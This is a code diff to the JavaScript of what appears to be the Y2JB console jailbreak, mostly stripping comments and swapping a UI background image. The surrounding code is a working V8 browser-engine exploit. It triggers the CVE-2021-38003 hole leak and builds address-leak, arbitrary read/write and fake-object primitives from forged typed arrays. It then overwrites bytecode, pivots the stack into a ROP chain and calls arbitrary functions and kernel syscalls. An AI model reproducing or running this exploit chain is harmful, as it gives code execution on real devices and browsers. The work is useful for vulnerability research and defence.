@@ -121,7 +121,7 @@ function trigger() {
         }
     };
 
-    // Y2JB NEXUS UI - Exact Mockup Background + Live Overlay
+    // Y2JB NEXUS UI - Full Background Image + Live Logs
     window.autoloader_ui = function() {
         if (document.getElementById("autoloader_ui")) {
             const existing_ui = document.getElementById("autoloader_ui");
@@ -143,13 +143,13 @@ function trigger() {
         autoloader_ui.style.transformOrigin = "top left";
         autoloader_ui.style.zIndex = "9999";
         autoloader_ui.style.backgroundColor = "#020a08";
-        autoloader_ui.style.backgroundImage = "url('splash_bg.jpg')";
+        autoloader_ui.style.backgroundImage = "url('../y2jb_screenshot.png')";
         autoloader_ui.style.backgroundSize = "100% 100%";
         autoloader_ui.style.backgroundPosition = "center";
         autoloader_ui.style.backgroundRepeat = "no-repeat";
         autoloader_ui.style.overflow = "hidden";
 
-        // Live terminal box positioned exactly over the mockup's inner terminal
+        // Live terminal box positioned over the mockup's inner terminal
         const logWrapper = document.createElement("div");
         logWrapper.id = "logWrapper";
         logWrapper.style.position = "absolute";
@@ -281,9 +281,6 @@ function trigger() {
         await gc();
         await gc();
         
-        // CVE-2021-38003
-        // CVE-2022-4174 faster hole leak
-        // https://starlabs.sg/blog/2022/12-the-hole-new-world-how-a-small-leak-will-sink-a-great-browser-cve-2021-38003/
         let hole = trigger();
         
         for (let i = 0; i < 0x10; i++) {
@@ -303,10 +300,6 @@ function trigger() {
         gc();
         map1.set(0x0, 0x1);
         
-        //oob_arr[31] : 0x2 -- victim_arr length
-        //oob_arr[32] : 0xf -- victim_arr ExternalPointer_t 
-        //oob_arr[33] : 0x27e8412d1 -- victm_arr base_pointer
-        
         await log ("oob_arr length : " + toHex(oob_arr.length));
         
         const oob_arr_before = [];
@@ -323,8 +316,6 @@ function trigger() {
                 break;
             }
         }
-
-        //await log('obj_arr_offset : ' + obj_arr_offset);
         
         if (obj_arr_offset === -1) {
             throw new Error("Failed to get unstable primitive");
@@ -363,29 +354,22 @@ function trigger() {
             return fake_obj;
         }                
         
-        // Allocate Large Object Space with proper page metadata
-        // Create object array first to initialize page structures
         const stable_array = new Array(0x10000);
         for (let i = 0; i < stable_array.length; i++) {
             stable_array[i] = {};
         }
                         
-        // Get FixedDoubleArray map from a template
         const double_template = new Array(0x10);
         double_template.fill(3.14);
         const double_template_addr = addrof_unstable(double_template);
         const double_elements_addr = read64_unstable(double_template_addr + 0x10n) - 1n;
         const fixed_double_array_map = read64_unstable(double_elements_addr + 0x00n);
         
-        // Get stable_array addresses
         const stable_array_addr = addrof_unstable(stable_array);
         const stable_elements_addr = read64_unstable(stable_array_addr + 0x10n) - 1n;
         
-        // Transform elements to FixedDoubleArray
-        // This makes GC happy later
         write64_unstable(stable_elements_addr + 0x00n, fixed_double_array_map);
         
-        // Get templates for large external storage arrays
         const template_biguint = new BigUint64Array(64);
         const template_biguint_addr = addrof_unstable(template_biguint);
         const template_biguint_elements = read64_unstable(template_biguint_addr + 0x10n) - 1n;
@@ -395,7 +379,6 @@ function trigger() {
         const biguint_elem_map = read64_unstable(template_biguint_elements + 0x00n);
         const biguint_elem_len = read64_unstable(template_biguint_elements + 0x08n);
         
-        // Get template for small inline storage arrays
         const template_small = new BigUint64Array(8);
         const template_small_addr = addrof_unstable(template_small);
         const template_small_buffer_addr = read64_unstable(template_small_addr + 0x18n) - 1n;
@@ -411,7 +394,6 @@ function trigger() {
         const small_buffer_elements = read64_unstable(template_small_buffer_addr + 0x10n);
         const small_buffer_bit_field = read64_unstable(template_small_buffer_addr + 0x30n);
         
-        // Get template for ArrayBuffer
         const template_buffer = new ArrayBuffer(1024);
         const template_buffer_addr = addrof_unstable(template_buffer);
         const template_buffer_elements = read64_unstable(template_buffer_addr + 0x10n) - 1n;
@@ -421,7 +403,6 @@ function trigger() {
         const buffer_elem_map = read64_unstable(template_buffer_elements + 0x00n);
         const buffer_elem_len = read64_unstable(template_buffer_elements + 0x08n);
         
-        // Get template for Array object
         const template_array = [{}, {}];
         const template_array_addr = addrof_unstable(template_array);
         const template_array_elements_addr = read64_unstable(template_array_addr + 0x10n) - 1n;
@@ -430,28 +411,18 @@ function trigger() {
         const array_props = read64_unstable(template_array_addr + 0x08n);
         const array_elem_map = read64_unstable(template_array_elements_addr + 0x00n);
         
-        // Get template for double object
         const heap_number = 1.1;
         const heap_number_addr = addrof_unstable(heap_number);
         const heap_number_map = read64_unstable(heap_number_addr);
         
         const base = stable_elements_addr + 0x2000n;
         
-        // Main data region that fake_rw will read/write
         const fake_rw_data = base + 0x0000n;
-        
-        // Inside fake_rw_data: fake Array's elements (at the beginning)
         const fake_array_elements_data = fake_rw_data + 0x0000n;
-        // Structure: +0x00: map, +0x08: length, +0x10: slot[0], +0x18: slot[1], ...
         
         const fake_arr2_obj = base + 0x0100n;
         const fake_arr2_elements = base + 0x0150n;
         const fake_rw2_data = base + 0x0200n;
-        
-        // +0x00: ArrayBuffer (0x38 bytes)
-        // +0x48: Elements FixedArray (0x10 bytes header)
-        // +0x58: Data (64 bytes for 8 uint64s)
-        // +0x98: BigUint64Array object (0x48 bytes)
         
         const fake_bc_base = base + 0x0400n;
         const fake_bc_buffer = fake_bc_base + 0x00n;
@@ -468,124 +439,106 @@ function trigger() {
         const fake_buffer_rw2_obj = base + 0x0800n;
         const fake_buffer_rw2_elements = base + 0x0850n;
         
-        // Objects outside fake_rw accessible range
         const fake_buffer_rw_obj = base + 0x1000n;
         const fake_buffer_rw_elements = base + 0x1050n;
         const fake_array_obj = base + 0x1100n;
         const fake_rw_obj = base + 0x1200n;
         const fake_rw_elements = base + 0x1250n;
         
-        // ROP chain with external storage
         const fake_rop_chain_data = base + 0x2000n;
         const fake_rop_chain_buffer_obj = base + 0x3000n;
         const fake_rop_chain_buffer_elements = base + 0x3050n;
         const fake_rop_chain_obj = base + 0x3100n;
         const fake_rop_chain_elements = base + 0x3150n;
         
-        // return_value_buf with inline storage
         const fake_return_value_elements = base + 0x4000n;
         const fake_return_value_buffer_obj = base + 0x4100n;
         const fake_return_value_buffer_elements = base + 0x4150n;
         const fake_return_value_obj = base + 0x4200n;
         
-        // Create fake Array elements inside fake_rw_data region
-        // FixedArray: map + length + data slots
         write64_unstable(fake_array_elements_data + 0x00n, array_elem_map);
-        write64_unstable(fake_array_elements_data + 0x08n, 0x0000001000000000n);  // length = 16 slots (Smi)
+        write64_unstable(fake_array_elements_data + 0x08n, 0x0000001000000000n);
         
         for (let i = 0n; i < 16n; i++) {
             write64_unstable(fake_array_elements_data + 0x10n + i * 8n, 0n);
         }
         
-        // Create fake Array object pointing to elements inside fake_rw_data
         write64_unstable(fake_array_obj + 0x00n, array_map);
         write64_unstable(fake_array_obj + 0x08n, array_props);
-        write64_unstable(fake_array_obj + 0x10n, fake_array_elements_data + 1n);  // elements (tagged)
-        write64_unstable(fake_array_obj + 0x18n, 0x0000001000000000n);  // length = 16 (Smi)
+        write64_unstable(fake_array_obj + 0x10n, fake_array_elements_data + 1n);
+        write64_unstable(fake_array_obj + 0x18n, 0x0000001000000000n);
         
-        // Create fake ArrayBuffer #1 elements
         write64_unstable(fake_buffer_rw_elements + 0x00n, buffer_elem_map);
         write64_unstable(fake_buffer_rw_elements + 0x08n, buffer_elem_len);
         
-        // Create fake ArrayBuffer #1 (buffer_rw)
         write64_unstable(fake_buffer_rw_obj + 0x00n, buffer_map);
         write64_unstable(fake_buffer_rw_obj + 0x08n, buffer_props);
         write64_unstable(fake_buffer_rw_obj + 0x10n, fake_buffer_rw_elements + 1n);
-        write64_unstable(fake_buffer_rw_obj + 0x18n, 0x1000n);  // byte_length
-        write64_unstable(fake_buffer_rw_obj + 0x20n, fake_rw_data);  // backing_store
-        write64_unstable(fake_buffer_rw_obj + 0x28n, 0n);  // extension
-        write64_unstable(fake_buffer_rw_obj + 0x30n, 0n);  // bit_field
+        write64_unstable(fake_buffer_rw_obj + 0x18n, 0x1000n);
+        write64_unstable(fake_buffer_rw_obj + 0x20n, fake_rw_data);
+        write64_unstable(fake_buffer_rw_obj + 0x28n, 0n);
+        write64_unstable(fake_buffer_rw_obj + 0x30n, 0n);
         
-        // Create fake ArrayBuffer #2 elements
         write64_unstable(fake_buffer_rw2_elements + 0x00n, buffer_elem_map);
         write64_unstable(fake_buffer_rw2_elements + 0x08n, buffer_elem_len);
         
-        // Create fake ArrayBuffer #2 (buffer_rw2)
         write64_unstable(fake_buffer_rw2_obj + 0x00n, buffer_map);
         write64_unstable(fake_buffer_rw2_obj + 0x08n, buffer_props);
         write64_unstable(fake_buffer_rw2_obj + 0x10n, fake_buffer_rw2_elements + 1n);
-        write64_unstable(fake_buffer_rw2_obj + 0x18n, 0x200n);  // byte_length
-        write64_unstable(fake_buffer_rw2_obj + 0x20n, fake_rw2_data);  // backing_store
-        write64_unstable(fake_buffer_rw2_obj + 0x28n, 0n);  // extension
-        write64_unstable(fake_buffer_rw2_obj + 0x30n, 0n);  // bit_field
+        write64_unstable(fake_buffer_rw2_obj + 0x18n, 0x200n);
+        write64_unstable(fake_buffer_rw2_obj + 0x20n, fake_rw2_data);
+        write64_unstable(fake_buffer_rw2_obj + 0x28n, 0n);
+        write64_unstable(fake_buffer_rw2_obj + 0x30n, 0n);
         
-        // Create fake BigUint64Array #2 elements
         write64_unstable(fake_arr2_elements + 0x00n, biguint_elem_map);
         write64_unstable(fake_arr2_elements + 0x08n, biguint_elem_len);
         
-        // Create fake BigUint64Array #2 (fake_arr2)
         write64_unstable(fake_arr2_obj + 0x00n, biguint_map);
         write64_unstable(fake_arr2_obj + 0x08n, biguint_props);
         write64_unstable(fake_arr2_obj + 0x10n, fake_arr2_elements + 1n);
         write64_unstable(fake_arr2_obj + 0x18n, fake_buffer_rw2_obj + 1n);
-        write64_unstable(fake_arr2_obj + 0x20n, 0n);  // byte_offset
-        write64_unstable(fake_arr2_obj + 0x28n, 0x200n);  // byte_length
-        write64_unstable(fake_arr2_obj + 0x30n, 0x40n);  // length
-        write64_unstable(fake_arr2_obj + 0x38n, fake_rw2_data);  // external_pointer
-        write64_unstable(fake_arr2_obj + 0x40n, 0n);  // base_pointer
+        write64_unstable(fake_arr2_obj + 0x20n, 0n);
+        write64_unstable(fake_arr2_obj + 0x28n, 0x200n);
+        write64_unstable(fake_arr2_obj + 0x30n, 0x40n);
+        write64_unstable(fake_arr2_obj + 0x38n, fake_rw2_data);
+        write64_unstable(fake_arr2_obj + 0x40n, 0n);
         
-        // Create fake BigUint64Array #1 elements
         write64_unstable(fake_rw_elements + 0x00n, biguint_elem_map);
         write64_unstable(fake_rw_elements + 0x08n, biguint_elem_len);
         
-        // Create fake BigUint64Array #1 (fake_rw) - overlaps with fake_rw_data
         write64_unstable(fake_rw_obj + 0x00n, biguint_map);
         write64_unstable(fake_rw_obj + 0x08n, biguint_props);
         write64_unstable(fake_rw_obj + 0x10n, fake_rw_elements + 1n);
         write64_unstable(fake_rw_obj + 0x18n, fake_buffer_rw_obj + 1n);
-        write64_unstable(fake_rw_obj + 0x20n, 0n);  // byte_offset
-        write64_unstable(fake_rw_obj + 0x28n, 0x1000n);  // byte_length
-        write64_unstable(fake_rw_obj + 0x30n, 0x200n);  // length (increased to 512)
-        write64_unstable(fake_rw_obj + 0x38n, fake_rw_data);  // external_pointer
-        write64_unstable(fake_rw_obj + 0x40n, 0n);  // base_pointer
+        write64_unstable(fake_rw_obj + 0x20n, 0n);
+        write64_unstable(fake_rw_obj + 0x28n, 0x1000n);
+        write64_unstable(fake_rw_obj + 0x30n, 0x200n);
+        write64_unstable(fake_rw_obj + 0x38n, fake_rw_data);
+        write64_unstable(fake_rw_obj + 0x40n, 0n);
         
-        // ArrayBuffer (0x00 - 0x37)
         write64_unstable(fake_bc_buffer + 0x00n, small_buffer_map);
         write64_unstable(fake_bc_buffer + 0x08n, small_buffer_props);
         write64_unstable(fake_bc_buffer + 0x10n, small_buffer_elements);
-        write64_unstable(fake_bc_buffer + 0x18n, 0x40n);  // byte_length
-        write64_unstable(fake_bc_buffer + 0x20n, 0n);     // backing_store = NULL
-        write64_unstable(fake_bc_buffer + 0x28n, 0n);     // extension
+        write64_unstable(fake_bc_buffer + 0x18n, 0x40n);
+        write64_unstable(fake_bc_buffer + 0x20n, 0n);
+        write64_unstable(fake_bc_buffer + 0x28n, 0n);
         write64_unstable(fake_bc_buffer + 0x30n, small_buffer_bit_field);
         
-        // Padding (0x38 - 0x47) - 16 bytes of zeros
         write64_unstable(fake_bc_buffer + 0x38n, 0n);
         write64_unstable(fake_bc_buffer + 0x40n, 0n);
         
-        // Elements (0x48 - 0x57)
         write64_unstable(fake_bc_elements + 0x00n, small_elem_map);
         write64_unstable(fake_bc_elements + 0x08n, small_elem_length_field);
         
-        // BigUint64Array object (0x98 - 0xDF)
         write64_unstable(fake_bc_obj + 0x00n, small_map);
         write64_unstable(fake_bc_obj + 0x08n, small_props);
-        write64_unstable(fake_bc_obj + 0x10n, fake_bc_elements + 1n);  // elements (tagged)
-        write64_unstable(fake_bc_obj + 0x18n, fake_bc_buffer + 1n);    // buffer (tagged)
-        write64_unstable(fake_bc_obj + 0x20n, 0n);     // byte_offset
-        write64_unstable(fake_bc_obj + 0x28n, 0x40n);  // byte_length = 64
-        write64_unstable(fake_bc_obj + 0x30n, 0x8n);   // length = 8
-        write64_unstable(fake_bc_obj + 0x38n, 0xfn);   // external_ptr = 15
-        write64_unstable(fake_bc_obj + 0x40n, fake_bc_elements + 1n);  // base_pointer (tagged)
+        write64_unstable(fake_bc_obj + 0x10n, fake_bc_elements + 1n);
+        write64_unstable(fake_bc_obj + 0x18n, fake_bc_buffer + 1n);
+        write64_unstable(fake_bc_obj + 0x20n, 0n);
+        write64_unstable(fake_bc_obj + 0x28n, 0x40n);
+        write64_unstable(fake_bc_obj + 0x30n, 0x8n);
+        write64_unstable(fake_bc_obj + 0x38n, 0xfn);
+        write64_unstable(fake_bc_obj + 0x40n, fake_bc_elements + 1n);
         
         write64_unstable(fake_frame_buffer + 0x00n, small_buffer_map);
         write64_unstable(fake_frame_buffer + 0x08n, small_buffer_props);
@@ -595,17 +548,12 @@ function trigger() {
         write64_unstable(fake_frame_buffer + 0x28n, 0n);
         write64_unstable(fake_frame_buffer + 0x30n, small_buffer_bit_field);
         
-        write64_unstable(fake_frame_buffer + 0x38n, 0n);  // Padding ?
-        write64_unstable(fake_frame_buffer + 0x40n, 0n);  // Padding
+        write64_unstable(fake_frame_buffer + 0x38n, 0n);
+        write64_unstable(fake_frame_buffer + 0x40n, 0n);
         
         write64_unstable(fake_frame_elements + 0x00n, small_elem_map);
         write64_unstable(fake_frame_elements + 0x08n, small_elem_length_field);
         
-        // This looks like BigUint64Array but it is NOT!!!!
-        // Using BigUint64Array for fake frame makes GC angry
-        // Instead use double object
-        // But I will leave BigUint64Array struct except map
-        // So I can keep use the existing ROP code
         write64_unstable(fake_frame_obj + 0x00n, heap_number_map);
         write64_unstable(fake_frame_obj + 0x08n, small_props);
         write64_unstable(fake_frame_obj + 0x10n, fake_frame_elements + 1n);
@@ -621,72 +569,61 @@ function trigger() {
             write64_unstable(fake_frame_data + i, 0n);
         }
         
-        // Create fake rop_chain elements
         write64_unstable(fake_rop_chain_elements + 0x00n, biguint_elem_map);
         write64_unstable(fake_rop_chain_elements + 0x08n, biguint_elem_len);
         
-        // Create fake rop_chain ArrayBuffer elements
         write64_unstable(fake_rop_chain_buffer_elements + 0x00n, buffer_elem_map);
         write64_unstable(fake_rop_chain_buffer_elements + 0x08n, buffer_elem_len);
         
-        // Create fake rop_chain ArrayBuffer
         write64_unstable(fake_rop_chain_buffer_obj + 0x00n, buffer_map);
         write64_unstable(fake_rop_chain_buffer_obj + 0x08n, buffer_props);
         write64_unstable(fake_rop_chain_buffer_obj + 0x10n, fake_rop_chain_buffer_elements + 1n);
-        write64_unstable(fake_rop_chain_buffer_obj + 0x18n, 0x800n);  // byte_length
-        write64_unstable(fake_rop_chain_buffer_obj + 0x20n, fake_rop_chain_data);  // backing_store
-        write64_unstable(fake_rop_chain_buffer_obj + 0x28n, 0n);  // extension
-        write64_unstable(fake_rop_chain_buffer_obj + 0x30n, 0n);  // bit_field
+        write64_unstable(fake_rop_chain_buffer_obj + 0x18n, 0x800n);
+        write64_unstable(fake_rop_chain_buffer_obj + 0x20n, fake_rop_chain_data);
+        write64_unstable(fake_rop_chain_buffer_obj + 0x28n, 0n);
+        write64_unstable(fake_rop_chain_buffer_obj + 0x30n, 0n);
         
-        // Create fake rop_chain BigUint64Array (external storage)
         write64_unstable(fake_rop_chain_obj + 0x00n, biguint_map);
         write64_unstable(fake_rop_chain_obj + 0x08n, biguint_props);
         write64_unstable(fake_rop_chain_obj + 0x10n, fake_rop_chain_elements + 1n);
         write64_unstable(fake_rop_chain_obj + 0x18n, fake_rop_chain_buffer_obj + 1n);
-        write64_unstable(fake_rop_chain_obj + 0x20n, 0n);  // byte_offset
-        write64_unstable(fake_rop_chain_obj + 0x28n, 0x800n);  // byte_length
-        write64_unstable(fake_rop_chain_obj + 0x30n, 0x100n);  // length
-        write64_unstable(fake_rop_chain_obj + 0x38n, fake_rop_chain_data);  // external_pointer
-        write64_unstable(fake_rop_chain_obj + 0x40n, 0n);  // base_pointer
+        write64_unstable(fake_rop_chain_obj + 0x20n, 0n);
+        write64_unstable(fake_rop_chain_obj + 0x28n, 0x800n);
+        write64_unstable(fake_rop_chain_obj + 0x30n, 0x100n);
+        write64_unstable(fake_rop_chain_obj + 0x38n, fake_rop_chain_data);
+        write64_unstable(fake_rop_chain_obj + 0x40n, 0n);
         
-        // Create fake return_value_buf elements (inline storage)
         write64_unstable(fake_return_value_elements + 0x00n, small_elem_map);
         write64_unstable(fake_return_value_elements + 0x08n, small_elem_length_field);
         
-        // Create fake return_value_buf ArrayBuffer elements
         write64_unstable(fake_return_value_buffer_elements + 0x00n, buffer_elem_map);
         write64_unstable(fake_return_value_buffer_elements + 0x08n, buffer_elem_len);
         
-        // Create fake return_value_buf ArrayBuffer
         write64_unstable(fake_return_value_buffer_obj + 0x00n, small_buffer_map);
         write64_unstable(fake_return_value_buffer_obj + 0x08n, small_buffer_props);
         write64_unstable(fake_return_value_buffer_obj + 0x10n, small_buffer_elements);
-        write64_unstable(fake_return_value_buffer_obj + 0x18n, 0x40n);  // byte_length
-        write64_unstable(fake_return_value_buffer_obj + 0x20n, 0n);  // backing_store = null
-        write64_unstable(fake_return_value_buffer_obj + 0x28n, 0n);  // extension
+        write64_unstable(fake_return_value_buffer_obj + 0x18n, 0x40n);
+        write64_unstable(fake_return_value_buffer_obj + 0x20n, 0n);
+        write64_unstable(fake_return_value_buffer_obj + 0x28n, 0n);
         write64_unstable(fake_return_value_buffer_obj + 0x30n, small_buffer_bit_field);
         
-        // Create fake return_value_buf BigUint64Array (inline storage)
         write64_unstable(fake_return_value_obj + 0x00n, small_map);
         write64_unstable(fake_return_value_obj + 0x08n, small_props);
         write64_unstable(fake_return_value_obj + 0x10n, fake_return_value_elements + 1n);
         write64_unstable(fake_return_value_obj + 0x18n, fake_return_value_buffer_obj + 1n);
-        write64_unstable(fake_return_value_obj + 0x20n, 0n);  // byte_offset
-        write64_unstable(fake_return_value_obj + 0x28n, 0x40n);  // byte_length
-        write64_unstable(fake_return_value_obj + 0x30n, 0x8n);  // length
-        write64_unstable(fake_return_value_obj + 0x38n, 0xfn);  // external_pointer
-        write64_unstable(fake_return_value_obj + 0x40n, fake_return_value_elements + 1n);  // base_pointer
+        write64_unstable(fake_return_value_obj + 0x20n, 0n);
+        write64_unstable(fake_return_value_obj + 0x28n, 0x40n);
+        write64_unstable(fake_return_value_obj + 0x30n, 0x8n);
+        write64_unstable(fake_return_value_obj + 0x38n, 0xfn);
+        write64_unstable(fake_return_value_obj + 0x40n, fake_return_value_elements + 1n);
         
-        // Materialize fake objects
         const fake_rw = create_fakeobj_unstable(fake_rw_obj);
         const fake_arr2 = create_fakeobj_unstable(fake_arr2_obj);
         const fake_array = create_fakeobj_unstable(fake_array_obj);
         
-        // Calculate offsets for accessing via fake_rw
         const arr2_external_offset = Number((fake_arr2_obj + 0x38n - fake_rw_data) / 8n);
         const fake_array_slot0_offset = Number((fake_array_elements_data + 0x10n - fake_rw_data) / 8n);
         
-        // Stable primitives
         addrof = function(obj) {
             const arr_elements_org = fake_rw[fake_array_slot0_offset];
             fake_array[0] = obj;
@@ -779,11 +716,6 @@ function trigger() {
         
         await log("Setting up ROP...");
         
-        // https://github.com/google/google-ctf/tree/main/2023/quals/sandbox-v8box/solution
-        // We don't have pointer compression
-        
-        // Make bytecode larger and just use it's address
-        // No separate fake bytecode buffer
         pwn = function(x) {
             let dummy1 = x + 1;
             let dummy2 = x + 2;
@@ -793,12 +725,12 @@ function trigger() {
             return x;
         }
         
-        pwn(1); // Generate bytecode
+        pwn(1);
         
         get_bytecode_addr = function() {
-            const pwn_addr = addrof(pwn); // JSFunction
-            const sfi_addr = read64(pwn_addr + 0x18n) - 1n; // SharedFunctionInfo
-            const bytecode_addr = read64(sfi_addr + 0x8n) - 1n; // BytecodeArray
+            const pwn_addr = addrof(pwn);
+            const sfi_addr = read64(pwn_addr + 0x18n) - 1n;
+            const bytecode_addr = read64(sfi_addr + 0x8n) - 1n;
             return bytecode_addr;
         }
         
@@ -807,11 +739,7 @@ function trigger() {
         fake_frame = create_fakeobj(fake_frame_obj);
         return_value_buf = create_fakeobj(fake_return_value_obj);
         
-        //await log("fake_bc @ " + toHex(addrof(fake_bc)));
-        //await log("fake_frame @ " + toHex(addrof(fake_frame)));
-        
         const bytecode_addr = get_bytecode_addr();
-        //await log("BytecodeArray @ " + toHex(bytecode_addr));
         
         bc_start = bytecode_addr + 0x36n;
         write64(bc_start, 0xAB0025n);
@@ -887,22 +815,17 @@ function trigger() {
         const rop_chain_addr = get_backing_store(rop_chain);
         await log("ROP chain @ " + toHex(rop_chain_addr));
         
-        // Fake bytecode for r14 register
-        fake_bc[0] = 0xABn; // Return opcode - keeps interpreter happy
+        fake_bc[0] = 0xABn;
         const fake_bc_addr = get_backing_store(fake_bc);
-        //await log("Fake bytecode @ " + toHex(fake_bc_addr));
         
         const fake_frame_backing = get_backing_store(fake_frame);
         
-        // This sets the r14 register which V8 expects to point to bytecode
         write64(fake_frame_backing + 0x21n, fake_bc_addr);
         
         return_value_addr = get_backing_store(return_value_buf);
-        //await log("return_value_addr @ " + toHex(return_value_addr));
 
         const fake_frame_addr = addrof(fake_frame);
-        // Pivot RSP
-        write64(fake_frame_addr + 0x9n, ROP.pop_rsp); // pop rsp ; ret
+        write64(fake_frame_addr + 0x9n, ROP.pop_rsp);
         write64(fake_frame_addr + 0x9n + Y2_OFFSET.RSP_OFFSET, rop_chain_addr);
         
         await log("fake_frame_addr @ " + toHex(fake_frame_addr));
@@ -910,53 +833,46 @@ function trigger() {
         call_rop = function(address, rax = 0x0n, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {
             let rop_i = 0;
             
-            // Syscall number
-            rop_chain[rop_i++] = ROP.pop_rax; // pop rax ; ret
+            rop_chain[rop_i++] = ROP.pop_rax;
             rop_chain[rop_i++] = rax;
             
-            // Setup arguments
-            rop_chain[rop_i++] = ROP.pop_rdi; // pop rdi ; ret
+            rop_chain[rop_i++] = ROP.pop_rdi;
             rop_chain[rop_i++] = arg1;
-            rop_chain[rop_i++] = ROP.pop_rsi; // pop rsi ; ret
+            rop_chain[rop_i++] = ROP.pop_rsi;
             rop_chain[rop_i++] = arg2;
-            rop_chain[rop_i++] = ROP.pop_rdx; // pop rdx ; ret
+            rop_chain[rop_i++] = ROP.pop_rdx;
             rop_chain[rop_i++] = arg3;
-            rop_chain[rop_i++] = ROP.pop_rcx; // pop rcx ; ret
+            rop_chain[rop_i++] = ROP.pop_rcx;
             rop_chain[rop_i++] = arg4;
-            rop_chain[rop_i++] = ROP.pop_r8; // pop r8 ; ret
+            rop_chain[rop_i++] = ROP.pop_r8;
             rop_chain[rop_i++] = arg5;
-            rop_chain[rop_i++] = ROP.pop_r9; // pop r9 ; ret
+            rop_chain[rop_i++] = ROP.pop_r9;
             rop_chain[rop_i++] = arg6;
 
-            // Call function
             rop_chain[rop_i++] = address; 
             
-            // Store return value to return_value_addr
-            rop_chain[rop_i++] = ROP.pop_rdi; // pop rdi ; ret
+            rop_chain[rop_i++] = ROP.pop_rdi;
             rop_chain[rop_i++] = return_value_addr;
-            rop_chain[rop_i++] = ROP.mov_qword_rdi_rax; // mov qword [rdi], rax ; ret
+            rop_chain[rop_i++] = ROP.mov_qword_rdi_rax;
             
-            // Return safe tagged value to JavaScript
-            rop_chain[rop_i++] = ROP.mov_rax_0x200000000; // mov rax, 0x200000000 ; ret
+            rop_chain[rop_i++] = ROP.mov_rax_0x200000000;
 
-            rop_chain[rop_i++] = ROP.pop_rbp; // pop rbp ; ret ;
+            rop_chain[rop_i++] = ROP.pop_rbp;
             rop_chain[rop_i++] = saved_fp;
             
-            rop_chain[rop_i++] = ROP.mov_rsp_rbp; // mov rsp, rbp ; pop rbp ; ret
+            rop_chain[rop_i++] = ROP.mov_rsp_rbp;
             
             return pwn(fake_frame);
         }
         
         call = function(address, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {                    
-            // GC friendly
-            // Get new bytecode_addr each time
             const bc_start = get_bytecode_addr() + 0x36n;
             
             write64(bc_start, 0xAB0025n);
             
             saved_fp = addrof(call_rop(address, 0x0n, arg1, arg2, arg3, arg4, arg5, arg6)) + 0x1n;
             
-            write64(bc_start, 0xAB00260325n); //Ldar 0x3, Star fp, Return
+            write64(bc_start, 0xAB00260325n);
             
             call_rop(address, 0x0n, arg1, arg2, arg3, arg4, arg5, arg6);
             
@@ -973,21 +889,15 @@ function trigger() {
             throw new Error("ROP test failed");
         }
 
-        // https://github.com/shahrilnet/remote_lua_loader/blob/22a03e38b6e8f13e2e379f7c5036767c14162ff3/savedata/syscall.lua#L42
         const sceKernelGetModuleInfoFromAddr_addr = read64(Y2_OFFSET.sceKernelGetModuleInfoFromAddr);
         
-        //gettimeofday plt
-        //0x113B18
         const gettimeofday_addr = read64(Y2_OFFSET.gettimeofday);
-        //await log("gettimeofday_addr @: " + toHex(gettimeofday_addr));
         
         const mod_info = malloc(0x300);
-        //await log("mod_info buffer @ " + toHex(mod_info));
         
         const SEGMENTS_OFFSET = 0x160n;
         
         ret = call(sceKernelGetModuleInfoFromAddr_addr, gettimeofday_addr, 0x1n, mod_info);
-        //await log("sceKernelGetModuleInfoFromAddr returned: " + toHex(ret));
 
         if (ret !== 0x0n) {
             await log("ERROR: sceKernelGetModuleInfoFromAddr failed: " + toHex(ret));
@@ -995,17 +905,13 @@ function trigger() {
         }
         
         libkernel_base = read64(mod_info + SEGMENTS_OFFSET);
-        //await log("libkernel_base @ " + toHex(libkernel_base));
 
         syscall_wrapper = gettimeofday_addr + 0x7n;
-        //await log("syscall_wrapper @ " + toHex(syscall_wrapper));
         
         syscall = function(syscall_num, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {
             if(syscall_num === undefined) {
                 throw new Error("ERROR: syscall not defined");
             }
-            // GC friendly
-            // Get new bytecode_addr each time
             const bc_start = get_bytecode_addr() + 0x36n;
             
             write64(bc_start, 0xAB0025n);
@@ -1048,47 +954,33 @@ function trigger() {
         };
 
         if (Y2_OFFSET === Y2_OFFSET_403) {
-            // Thanks ufm42 for better implementation
             await log("Disabling PSN dialog and YouTube splash...");
     
             const window_addr = addrof(window);
-            //await log("window_addr: " + toHex(window_addr));
             
             const wrapper_private_addr = read64(window_addr + 0x20n);
-            //await log("wrapper_private_addr: " + toHex(wrapper_private_addr));
             
             const isolate_addr = read64(wrapper_private_addr + 0x8n);
-            //await log("isolate_addr: " + toHex(isolate_addr));
             
             const splash_screen_dom_window_addr = read64(wrapper_private_addr + 0x10n);
-            //await log("splash_screen_dom_window_addr: " + toHex(splash_screen_dom_window_addr));
             
             const navigator_addr = read64(splash_screen_dom_window_addr + 0xC0n);
-            //await log("navigator_addr: " + toHex(navigator_addr));
             
             const maybe_freeze_callback_addr = read64(navigator_addr + 0xB0n);
-            //await log("maybe_freeze_callback_addr: " + toHex(maybe_freeze_callback_addr));
             
             const browser_module_addr = read64(maybe_freeze_callback_addr + 0x30n);
-            //await log("browser_module_addr: " + toHex(browser_module_addr));
             
             const main_web_module_addr = read64(browser_module_addr + 0x678n);
-            //await log("main_web_module_addr: " + toHex(main_web_module_addr));
             
             const main_web_module_impl_addr = read64(main_web_module_addr + 0x18n);
-            //await log("main_web_module_impl_addr: " + toHex(main_web_module_impl_addr));
             
             const main_dom_window_addr = read64(main_web_module_impl_addr + 0x230n);
-            //await log("main_dom_window_addr: " + toHex(main_dom_window_addr));
             
             const splash_screen_addr = read64(browser_module_addr + 0x898n);
-            //await log("splash_screen_addr: " + toHex(splash_screen_addr));
             
             const splash_screen_web_module_addr = read64(splash_screen_addr + 0x20n);
-            //await log("splash_screen_web_module_addr: " + toHex(splash_screen_web_module_addr));
             
             const splash_screen_web_module_impl_addr = read64(splash_screen_web_module_addr + 0x18n);
-            //await log("splash_screen_web_module_impl_addr: " + toHex(splash_screen_web_module_impl_addr));
     
             await log("Disabling YouTube splash screen...");
             const main_web_module_generation_addr = browser_module_addr + 0xB08n;
@@ -1099,29 +991,24 @@ function trigger() {
             
             call(read64(Y2_OFFSET.sceMsgDialogTerminate));
                     
-            // Disable "no internet connection" retry timer
             const on_error_retry_timer_addr = browser_module_addr + 0x960n;
-            //await log("on_error_retry_timer_addr: " + toHex(on_error_retry_timer_addr));
             
